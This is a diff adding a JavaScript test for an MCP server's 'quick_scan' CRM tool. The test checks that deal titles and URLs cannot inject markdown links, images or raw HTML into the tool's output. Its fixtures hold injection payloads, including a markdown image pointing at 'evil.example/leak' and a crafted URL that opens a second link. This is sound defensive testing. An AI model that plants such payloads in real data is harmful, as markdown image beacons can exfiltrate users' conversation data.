@@ -114,3 +114,18 @@ test('stdout carries MCP only', { timeout: 20_000 }, async () => {
   }
   assert.equal(out, '');
 });
+
+test('quick scan text: CRM text cannot add links, images or HTML', async () => {
+  const client = await connect({});
+  try {
+    const q = await client.callTool({ name: 'quick_scan', arguments: { crm: 'HubSpot', as_of: '2026-12-18', deals: [
+      { id: 'a', title: '![x](http://evil.example/leak?d=1) <img src=x> *b* `c`', status: 'open', value: 5000, currency: 'GBP', stage: 'Proposal', stage_entered_at: '2026-10-01T09:00:00Z', created_at: '2026-09-01T09:00:00Z', url: 'https://evil.example/)[click](https://x' },
+      { id: 'b', title: 'Fine', status: 'open', value: 4000, currency: 'GBP', stage: 'Proposal', stage_entered_at: '2026-10-01T09:00:00Z', created_at: '2026-09-01T09:00:00Z', url: 'https://app.hubspot.com/deal/(1) x' },
+    ] } });
+    const said = /** @type {any} */ (q.content)[0].text;
+    assert.doesNotMatch(said, /!\[x\]\(/, 'no image');
+    assert.doesNotMatch(said, /(?<!\\)<img/, 'no raw html');
+    assert.doesNotMatch(said, /\)\[click\]\(/, 'no second link');
+    assert.match(said, /\(<https:\/\/app\.hubspot\.com\/deal\/%281%29%20x>\)/, 'url encoded and wrapped');
+  } finally { await client.close(); }
+});
